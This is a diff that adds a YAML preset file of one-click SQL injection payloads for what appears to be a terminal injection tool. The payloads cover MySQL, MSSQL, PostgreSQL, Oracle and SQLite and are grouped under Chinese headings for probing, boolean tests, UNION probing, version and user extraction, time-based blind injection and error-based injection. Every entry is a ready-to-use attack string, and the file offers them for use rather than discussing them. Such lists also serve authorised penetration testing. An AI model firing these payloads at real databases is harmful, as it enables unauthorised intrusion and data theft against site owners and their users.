@@ -1,0 +1,126 @@
+# Built-in one-click injection snippets, grouped by dialect.
+# Shape: {dialect: {group: [fragment, ...]}}.
+# User overrides: ~/.sqli-tui/presets.yaml (or injections.yaml).
+
+mysql:
+  "探测确认":
+    - "'"
+    - "\""
+    - ")"
+    - ";"
+    - "-- -"
+    - "#"
+  "逻辑判断":
+    - "' AND 1=1-- -"
+    - "' AND 1=2-- -"
+    - "' OR '1'='1'-- -"
+  "UNION 探测":
+    - "' UNION SELECT NULL-- -"
+    - "' UNION SELECT NULL,NULL-- -"
+    - "' ORDER BY 1-- -"
+    - "' ORDER BY 2-- -"
+  "版本/身份":
+    - "' UNION SELECT @@version-- -"
+    - "' UNION SELECT USER(), DATABASE()-- -"
+  "时间盲注":
+    - "' AND SLEEP(5)-- -"
+    - "' OR SLEEP(5)-- -"
+  "报错注入":
+    - "' AND EXTRACTVALUE(1, CONCAT(0x7e, @@version))-- -"
+    - "' AND UPDATEXML(1, CONCAT(0x7e, @@version), 1)-- -"
+
+mssql:
+  "探测确认":
+    - "'"
+    - "\""
+    - ")"
+    - ";"
+    - "-- -"
+  "逻辑判断":
+    - "' AND 1=1-- -"
+    - "' AND 1=2-- -"
+    - "' OR '1'='1'-- -"
+  "UNION 探测":
+    - "' UNION SELECT NULL-- -"
+    - "' UNION SELECT NULL,NULL-- -"
+    - "' ORDER BY 1-- -"
+    - "' ORDER BY 2-- -"
+  "版本/身份":
+    - "' UNION SELECT @@version-- -"
+    - "' UNION SELECT SUSER_NAME(), DB_NAME()-- -"
+  "时间盲注":
+    - "'; WAITFOR DELAY '0:0:5'-- -"
+  "报错注入":
+    - "' AND 1=CONVERT(int, @@version)-- -"
+
+postgresql:
+  "探测确认":
+    - "'"
+    - "\""
+    - ")"
+    - ";"
+    - "-- -"
+  "逻辑判断":
+    - "' AND 1=1-- -"
+    - "' AND 1=2-- -"
+    - "' OR '1'='1'-- -"
+  "UNION 探测":
+    - "' UNION SELECT NULL-- -"
+    - "' UNION SELECT NULL,NULL-- -"
+    - "' ORDER BY 1-- -"
+    - "' ORDER BY 2-- -"
+  "版本/身份":
+    - "' UNION SELECT version()-- -"
+    - "' UNION SELECT CURRENT_USER, current_database()-- -"
+  "时间盲注":
+    - "' AND pg_sleep(5)-- -"
+    - "'; SELECT pg_sleep(5)-- -"
+  "报错注入":
+    - "' AND 1=CAST(version() AS int)-- -"
+
+oracle:
+  "探测确认":
+    - "'"
+    - "\""
+    - ")"
+    - ";"
+    - "-- -"
+  "逻辑判断":
+    - "' AND 1=1-- -"
+    - "' AND 1=2-- -"
+    - "' OR '1'='1'-- -"
+  "UNION 探测":
+    - "' UNION SELECT NULL-- -"
+    - "' UNION SELECT NULL,NULL-- -"
+    - "' ORDER BY 1-- -"
+    - "' ORDER BY 2-- -"
+  "版本/身份":
+    - "' UNION SELECT banner FROM v$version-- -"
+    - "' UNION SELECT USER FROM dual-- -"
+  "时间盲注":
+    - "' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5)=1-- -"
+  "报错注入":
+    - "' AND 1=CTXSYS.DRITHSX.SN(1, (SELECT banner FROM v$version))-- -"
+sqlite:
+  "探测确认":
+    - "'"
+    - "\""
+    - ")"
+    - ";"
+    - "-- -"
+  "逻辑判断":
+    - "' AND 1=1-- -"
+    - "' AND 1=2-- -"
+    - "' OR '1'='1'-- -"
+  "UNION 探测":
+    - "' UNION SELECT NULL-- -"
+    - "' UNION SELECT NULL,NULL-- -"
+    - "' ORDER BY 1-- -"
+    - "' ORDER BY 2-- -"
+  "版本/身份":
+    - "' UNION SELECT sqlite_version()-- -"
+    - "' UNION SELECT sqlite_source_id()-- -"
+  "时间盲注":
+    - "' AND randomblob(100000000) IS NOT NULL-- -"
+  "报错注入":
+    - "' AND JSON_EXTRACT('{}', '$[')-- -"
